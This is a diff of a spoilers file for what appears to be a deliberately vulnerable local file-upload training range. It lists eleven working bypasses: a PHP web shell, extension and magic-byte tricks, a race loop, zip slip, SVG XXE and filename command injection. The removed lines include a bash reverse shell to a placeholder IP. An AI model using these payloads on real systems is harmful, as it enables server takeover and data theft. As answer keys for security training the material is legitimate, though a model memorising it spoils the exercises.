@@ -1,129 +1,143 @@
-# SOLUTIONS — File Upload range (spoilers)
+# Solutions · File upload (Stopbath)
 
-All commands assume the app at `http://127.0.0.1:8080`. Flags are random for every new container, so they're not listed here: each lab says where its flag comes from.
+Spoilers. Flags are random for every new container, so this file shows how each key is read.
+`tests/solve.py` does the same over HTTP.
 
-A reusable web shell:
+App: `http://127.0.0.1:8280`
 
 ```bash
-printf '%s' '<?php system($_GET["cmd"]); ?>' > sh.php
+cd "$(mktemp -d)"
+B=http://127.0.0.1:8280
+printf '<?php system($_GET[0]); ?>' > shell.php
+run() { curl -s -G "$B/$1/files/$2" --data-urlencode "0=${3:-cat key-*.txt}"; echo; }
 ```
 
-| # | App | Intended bug | Flag source |
-|---|-----|--------------|-------------|
-| 1 | PixelFrame | client-side-only validation | `/flags/clientside.flag` (RCE) |
-| 2 | MemeForge | trusts the request `Content-Type` | `/flags/contenttype.flag` (RCE) |
-| 3 | CareerDrop | extension blacklist (misses `.phtml`) | `/flags/extension.flag` (RCE) |
-| 4 | SnapID | magic-byte check → polyglot | `/flags/magic.flag` (RCE) |
-| 5 | DriveNest | path traversal via "save as" name | `/flags/traversal.flag` (RCE) |
-| 6 | HostBay | `.htaccess` override (`AddType`) | `/flags/htaccess.flag` (RCE) |
-| 7 | InvoiceForge | SSRF via server-side PDF render | internal endpoint token |
-| 8 | VectorLab | XXE in SVG parsing | `/flags/svgxxe.flag` (file read) |
-| 9 | SafeVault | race: upload-then-delete window | `/flags/race.flag` (RCE) |
-| 10 | BulkPix | zip-slip (unsanitised entry names) | `/flags/zipslip.flag` (RCE) |
-| 11 | DevShare | WebDAV `PUT` write + execute | `/flags/putdav.flag` (RCE) |
+The files to upload are written to a scratch folder. `run TRAY FILE [COMMAND]` asks for a file you
+uploaded to a tray and gives it a command to run. Without a command it prints the key.
+
+| # | Tray | What it checks | What gets through |
+|---|------|----------------|-------------------|
+| 1 | Front counter | the extension, in the browser | any request not made by the page |
+| 2 | Proof sheets | the `Content-Type` of the part | `type=image/png` |
+| 3 | Print orders | a list of banned extensions | `.phtml` (or `.phar`) |
+| 4 | Negatives | the name contains a picture's extension | `shell.jpg.php` |
+| 5 | Flatbed scans | the first bytes | `GIF89a` in front of the code |
+| 6 | Retouching | removes `.php`, `.phtml`, `.phar` once | `shell.p.phphp` |
+| 7 | Album inbox | nothing: the inbox never runs anything | `save_as=../shell.php` |
+| 8 | Drying line | name and first bytes, after keeping the file | asking for it before it is deleted |
+| 9 | Contact sheets | a zip, unpacked where nothing runs | an entry called `../../shell.php` |
+| 10 | Frames | `.svg` only, parsed as XML | an external entity |
+| 11 | Labels | extension, first bytes, a still folder | the file name, in a command line |
 
 ---
 
-### 1 · PixelFrame — client-side only
-The only check runs in the browser. Send a PHP file straight to the server:
+## 1 · Front counter
+
 ```bash
-curl -F 'photo=@sh.php' http://127.0.0.1:8080/u_clientside/
-curl 'http://127.0.0.1:8080/u_clientside/store/sh.php?cmd=cat+/flags/clientside.flag'
+curl -s -o /dev/null -F 'file=@shell.php' $B/counter
+run counter shell.php
 ```
 
-### 2 · MemeForge — Content-Type
-The server believes the part's declared MIME type. Lie about it:
+The only check is the script on the page. The server keeps whatever it is sent.
+
+## 2 · Proof sheets
+
 ```bash
-curl -F 'file=@sh.php;type=image/png' http://127.0.0.1:8080/u_contenttype/
-curl 'http://127.0.0.1:8080/u_contenttype/store/sh.php?cmd=cat+/flags/contenttype.flag'
+curl -s -o /dev/null -F 'file=@shell.php;type=image/png' $B/proofs
+run proofs shell.php
 ```
 
-### 3 · CareerDrop — extension blacklist
-The denylist blocks `.php`, `.php5`, `.phar`… but not `.phtml` (which executes here).
-Fuzz with PayloadsAllTheThings `Extension PHP/extensions.lst` (Burp Intruder / ffuf); the
-hit is `.phtml`:
+## 3 · Print orders
+
 ```bash
-curl -F 'cv=@sh.php;filename=cv.phtml' http://127.0.0.1:8080/u_extension/
-curl 'http://127.0.0.1:8080/u_extension/store/cv.phtml?cmd=cat+/flags/extension.flag'
+curl -s -o /dev/null -F 'file=@shell.php;filename=shell.phtml' $B/prints
+run prints shell.phtml
 ```
 
-### 4 · SnapID — magic bytes (polyglot)
-It reads the real leading bytes. Prepend a GIF header, keep a `.php` name:
+The list bans `php`, `php3`, `php4`, `php5`, `php7`, `pht`, `phps` and a few scripts, in any
+case. The web server runs `.php`, `.phtml` and `.phar`.
+
+## 4 · Negatives
+
 ```bash
-printf '%s' 'GIF89a;<?php system($_GET["cmd"]);?>' > snap.php
-curl -F 'snap=@snap.php' http://127.0.0.1:8080/u_magic/
-curl 'http://127.0.0.1:8080/u_magic/store/snap.php?cmd=cat+/flags/magic.flag'
+curl -s -o /dev/null -F 'file=@shell.php;filename=shell.jpg.php' $B/negatives
+run negatives shell.jpg.php
 ```
 
-### 5 · DriveNest — path traversal (save-as)
-The **Save as** field builds the destination path unsanitised. Walk out of `store/` onto the
-theme file the app `include`s on every render. Use a shell that stays quiet when `cmd` is
-empty so the page keeps rendering:
+`preg_match('/\.(jpe?g|png|gif)/i', $name)` has no `$` at the end: it is happy to find the
+extension in the middle.
+
+## 5 · Flatbed scans
+
 ```bash
-printf '%s' '<?php if(!empty($_GET["cmd"])) system($_GET["cmd"]); ?>' > skin.php
-curl -F 'doc=@skin.php' --form-string 'save_as=../theme/skin.php' http://127.0.0.1:8080/u_traversal/
-curl 'http://127.0.0.1:8080/u_traversal/?cmd=cat+/flags/traversal.flag'
+printf 'GIF89a<?php system($_GET[0]); ?>' > scan.php
+curl -s -o /dev/null -F 'file=@scan.php' $B/scans
+run scans scan.php
 ```
 
-### 6 · HostBay — .htaccess override
-Scripts are blocked, but `.htaccess` and images aren't. Map `.jpg` to the PHP handler, then
-upload a `.jpg` web shell:
+## 6 · Retouching
+
 ```bash
-printf '%s\n' 'AddType application/x-httpd-php .jpg' > dot.htaccess
-printf '%s' '<?php system($_GET["cmd"]); ?>' > shell.jpg
-curl -F 'asset=@dot.htaccess;filename=.htaccess' http://127.0.0.1:8080/u_htaccess/
-curl -F 'asset=@shell.jpg' http://127.0.0.1:8080/u_htaccess/
-curl 'http://127.0.0.1:8080/u_htaccess/store/shell.jpg?cmd=cat+/flags/htaccess.flag'
+curl -s -o /dev/null -F 'file=@shell.php;filename=shell.p.phphp' $B/retouch
+run retouch shell.php
 ```
 
-### 7 · InvoiceForge — SSRF → PDF
-The **Notes** field is dropped raw into HTML that `wkhtmltopdf` renders server-side. Make the
-renderer fetch the loopback-only internal endpoint; the token lands in the PDF:
+`str_ireplace('.php', '', 'shell.p.phphp')` takes out the `.php` in the middle and leaves
+`shell.php`. The replacement is not run again on its own result.
+
+## 7 · Album inbox
+
 ```bash
-curl -s http://127.0.0.1:8080/u_ssrfpdf/ \
-  --data 'build=1' --data 'bill_to=x' --data 'item=y' --data 'price=z' \
-  --data-urlencode 'notes=<iframe src="http://127.0.0.1:8080/u_ssrfpdf/internal.php" width=600 height=140></iframe>'
-# open the returned /u_ssrfpdf/store/invoice_*.pdf — the billing_token is the flag
+curl -s -o /dev/null -F 'file=@shell.php' -F 'save_as=../shell.php' $B/albums
+run albums shell.php
 ```
 
-### 8 · VectorLab — SVG XXE
-The "optimiser" parses the SVG as XML with external entities on, and echoes its text. Read a
-local file:
+The destination is `'files/inbox/' . $save_as`. One `../` puts the file in `files/`, where the
+usual rule applies.
+
+## 8 · Drying line
+
 ```bash
-cat > xxe.svg <<'EOF'
+curl -s -o /dev/null -F 'file=@shell.php' $B/drying &
+for i in $(seq 30); do run drying shell.php | grep -o 'FLAG{[^}]*}' && break; sleep 0.1; done; wait
+```
+
+The file is moved to `files/` first, the scanner takes a second and a half, and only then is
+the file deleted. A `.php` that starts like a GIF is deleted too: the scanner checks the name
+as well.
+
+## 9 · Contact sheets
+
+```bash
+python3 -c "import zipfile; z=zipfile.ZipFile('sheet.zip','w'); z.writestr('../../shell.php', open('shell.php').read()); z.close()"
+curl -s -o /dev/null -F 'file=@sheet.zip' $B/contact
+run contact shell.php
+```
+
+Every entry is written to `files/sheets/<number>/` plus its name. Two `../` leave the sheet's
+folder and the sheets folder.
+
+## 10 · Frames
+
+```bash
+cat > frame.svg <<'XML'
 <?xml version="1.0"?>
-<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///flags/svgxxe.flag">]>
-<svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
-EOF
-curl -F 'logo=@xxe.svg' http://127.0.0.1:8080/u_svgxxe/   # flag shows in "Extracted text"
+<!DOCTYPE svg [<!ENTITY key SYSTEM "file:///srv/stopbath/frames/secret.txt">]>
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="30"><title>&key;</title></svg>
+XML
+curl -s -F 'file=@frame.svg' $B/frames | grep -o 'FLAG{[^}]*}'
 ```
 
-### 9 · SafeVault — race condition
-A non-image is written first, then deleted ~2s later. Hit it in the window:
+The drawing is loaded with `LIBXML_NOENT`, which replaces entities, and the title goes on the
+shelf label.
+
+## 11 · Labels
+
 ```bash
-curl -F 'doc=@sh.php;filename=r.php' http://127.0.0.1:8080/u_race/
-# fire immediately, in a loop:
-while true; do curl -s 'http://127.0.0.1:8080/u_race/store/r.php?cmd=cat+/flags/race.flag'; done
+printf 'GIF89a' > print.gif
+curl -s -F 'file=@print.gif;filename="x;cat key-*.txt;#.jpg"' $B/labels | grep -o 'FLAG{[^}]*}'
 ```
 
-### 10 · BulkPix — zip slip
-Entry names aren't sanitised before extraction. Craft a zip whose entry walks out of the
-extract dir into the web-served folder:
-```bash
-python3 -c "import zipfile; z=zipfile.ZipFile('slip.zip','w'); z.writestr('../../shell.php','<?php system(\$_GET[\"cmd\"]);?>'); z.close()"
-curl -F 'album=@slip.zip' http://127.0.0.1:8080/u_zipslip/
-curl 'http://127.0.0.1:8080/u_zipslip/shell.php?cmd=cat+/flags/zipslip.flag'
-```
-
-### 11 · DevShare — WebDAV PUT
-`OPTIONS` shows `PUT` is allowed. Write a `.php` with the method itself, then run it:
-```bash
-curl -X OPTIONS -i http://127.0.0.1:8080/u_putdav/files/          # Allow: ... PUT
-curl -X PUT --data-binary @sh.php http://127.0.0.1:8080/u_putdav/files/shell.php
-curl 'http://127.0.0.1:8080/u_putdav/files/shell.php?cmd=cat+/flags/putdav.flag'
-```
-
----
-
-**From web shell to reverse shell** (any RCE lab): start `nc -lvnp 443`, then
-`?cmd=bash -c 'bash -i >%26 /dev/tcp/YOUR_IP/443 0>%261'` (URL-encode the `&` as `%26`).
+The label is the output of `sha1sum files/prints/NAME`, built as text. The name ends in
+`.jpg`, the file starts like a GIF, and the shell reads the name as three things: a checksum
+of a file that does not exist, your command, and a comment.
